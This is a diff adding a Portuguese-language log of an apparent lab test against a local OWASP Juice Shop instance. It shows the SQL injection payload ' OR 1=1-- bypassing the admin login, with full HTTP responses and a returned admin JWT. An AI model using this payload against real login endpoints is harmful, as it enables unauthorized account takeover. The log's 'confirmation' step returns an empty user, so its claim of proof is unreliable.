@@ -1,0 +1,75 @@
+# JS-01 — SQL Injection no login do Juice Shop (http://127.0.0.1:3000) — 2026-11-28 05:51:48 UTC
+# Endpoint: POST /rest/user/login  | Corpo JSON {email,password}
+# Categoria: Injection (A03:2021) | Desafio 'Login Admin' (2 estrelas, confirmado no recon)
+# ============================================================================
+
+## TENTATIVA 1 (esperada FALHA) — login normal com senha errada
+### Requisição:
+POST /rest/user/login HTTP/1.1
+Content-Type: application/json
+{"email":"admin@juice-sh.op","password":"senha-errada-123"}
+### Resposta (full):
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Content-Length: 26
+ETag: W/"1a-ARJvVK+smzAF3QQve2mDSG+3Eus"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:51:48 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+Invalid email or password.
+
+## TENTATIVA 2 (esperada SUCESSO) — SQL Injection no campo email
+### Payload no email: ' OR 1=1--   (fecha a aspa, injeta OR verdadeiro, comenta o resto)
+### Requisição:
+POST /rest/user/login HTTP/1.1
+Content-Type: application/json
+{"email":"' OR 1=1--","password":"qualquer"}
+### Resposta (full, salva integra em raw/js01-login-sqli.json):
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-jrNUJ35zG0IeRMtEhGja6PblBUg"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:51:48 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yOCAwNDowMzoxNC41MjYgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yOCAwNDowMzoxNC41MjYgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU4NDUxMDh9.DWTPJcRIjA1UzyfbzmUBEIiayL0t_1zyGT8XjdqeUZlN00veC8IZWVsD4c7MdI47GTlOqmmki5Vx1Yu7HyXjwKpLqD6Gt4k9Gm3TJ2ufRXG6tHTgmbCCTQwrxUK_NbtCp2gGDEH7ggtQrcv50u4ypx3G-bizRSuEtp9gkbt-3m0","bid":1,"umail":"admin@juice-sh.op"}}
+
+## Extração do token e prova de identidade
+### JWT obtido (payload decodificado — prova que é o admin):
+  email: admin@juice-sh.op
+  id: 1
+  role: admin
+  deletedAt: None
+
+### Confirmação independente via GET /rest/user/whoami com o token:
+$ curl -s -i http://127.0.0.1:3000/rest/user/whoami -H "Authorization: Bearer <TOKEN>"
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 11
+ETag: W/"b-/5bSboVjVhGw3qRgvUfZjE1r1Ns"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:51:48 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"user":{}}
+# fim 2026-11-28 05:51:48 UTC
